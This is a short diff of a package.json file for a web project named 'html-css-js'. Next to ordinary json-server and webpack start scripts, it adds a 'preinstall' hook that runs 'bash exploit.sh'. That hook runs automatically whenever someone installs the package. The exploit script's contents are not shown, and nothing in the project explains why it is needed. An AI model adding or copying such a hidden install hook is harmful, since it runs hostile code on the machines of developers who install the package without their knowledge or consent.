@@ -2,6 +2,7 @@
   "name": "html-css-js",
   "version": "1.0.0",
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "start-json-server": "json-server --watch db.json",
     "start": "webpack && npx webpack serve"
   },
